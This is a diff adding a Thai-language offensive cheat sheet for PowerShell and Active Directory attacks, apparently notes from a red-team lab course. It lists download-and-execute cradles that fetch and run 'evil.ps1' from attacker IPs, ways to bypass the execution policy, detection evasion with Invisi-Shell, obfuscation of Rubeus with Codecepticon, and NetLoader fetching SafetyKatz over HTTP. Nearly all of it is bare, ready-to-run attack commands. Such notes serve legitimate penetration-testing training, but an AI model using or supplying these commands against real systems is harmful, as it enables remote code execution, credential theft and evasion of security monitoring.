@@ -1,0 +1,26 @@
+**1. การโหลดสคริปต์ มอดูล และการข้ามระบบป้องกัน (Script Loading, Modules & Tradecraft)**
+- **การโหลดสคริปต์และมอดูล**:
+    - โหลดสคริปต์ด้วย Dot Sourcing: `. C:\AD\Tools\PowerView.ps1`
+    - โหลด Active Directory Module: `Import-Module C:\AD\Tools\ADModule-master\ActiveDirectory\ActiveDirectory.psd1`
+    - โหลด DLL และ PSD1 ของ AD Module:
+        - `Import-Module C:\AD\Tools\ADModule-master\Microsoft.ActiveDirectory.Management.dll`
+        - `Import-Module C:\AD\Tools\ADModule-master\ActiveDirectory\ActiveDirectory.psd1`
+    - แสดงคำสั่งทั้งหมดในมอดูล: `Get-Command -Module <modulename>`
+- **Download Execute Cradles (การรันสคริปต์จากหน่วยความจำผ่าน HTTP)**:
+    - `iex (New-Object Net.WebClient).DownloadString('https://webserver/payload.ps1')`
+    - `$ie=New-Object -ComObject InternetExplorer.Application;$ie.visible=$False;$ie.navigate('http://192.168.230.1/evil.ps1 ');sleep 5;$response=$ie.Document.body.innerHTML;$ie.quit();iex $response`
+    - `iex (iwr 'http://192.168.230.1/evil.ps1')`
+    - `$h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://192.168.230.1/evil.ps1',$false);$h.send();iex $h.responseText`
+    - `$wr = [System.NET.WebRequest]::Create("http://192.168.230.1/evil.ps1"); $r = $wr.GetResponse(); IEX ([System.IO.StreamReader]($r.GetResponseStream())).ReadToEnd()`
+- **การข้าม Execution Policy**:
+    - `powershell -ExecutionPolicy bypass`
+    - `powershell -c <cmd>`
+    - `powershell -encodedcommand`
+    - `$env:PSExecutionPolicyPreference="bypass"`
+- **การข้ามระบบตรวจจับด้วย Invisi-Shell**:
+    - สิทธิ์ Admin: `RunWithPathAsAdmin.bat`
+    - สิทธิ์ Non-Admin: `RunWithRegistryNonAdmin.bat`
+- **การสับสนโค้ดด้วย Codecepticon**:
+    - `C:\AD\Tools\Codecepticon.exe --action obfuscate --module csharp --verbose --path "C:\AD\Tools\Rubeus-master\Rubeus.sln" --map-file " C:\AD\Tools\Rubeus-master\Mapping.html" --profile rubeus --rename ncefpavs --rename-method markov --markov-min-length 3 --markov-max-length 10 --markov-min-words 3 --markov-max-words 5 --string-rewrite --string-rewrite-method xor`
+- **การส่ง Payload ผ่าน NetLoader**:
+    - `C:\Users\Public\Loader.exe -path http://172.16.100.X/SafetyKatz.exe`
